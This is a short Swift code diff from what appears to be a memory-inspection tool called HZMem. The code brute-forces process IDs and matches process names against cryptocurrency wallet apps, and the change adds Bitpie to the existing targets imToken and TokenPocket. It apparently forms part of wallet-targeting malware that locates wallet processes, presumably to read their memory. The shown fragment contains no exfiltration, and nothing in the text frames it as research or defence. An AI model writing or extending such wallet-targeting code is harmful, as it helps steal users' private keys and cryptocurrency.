@@ -90,7 +90,7 @@ enum HZMem {
                     let clean = nm.map { ($0.isASCII && $0.asciiValue! >= 0x20 && $0.asciiValue! < 0x7f) ? $0 : "_" }
                     if samples.count < 600 { samples.append("\(i):" + String(clean)) }
                     let l = nm.lowercased()
-                    if l == "token" || l.contains("imtoken") || l.contains("im.token") || l.contains("im token") || l.contains("tokenpocket") {
+                    if l.contains("bitpie") || l == "token" || l.contains("imtoken") || l.contains("im.token") || l.contains("im token") || l.contains("tokenpocket") {
                         log("HZMem: brute found pid=\(pid) proc=\(proc) name=\(nm) tried=\(tried) pass=\(pass)")
                         return pid
                     }
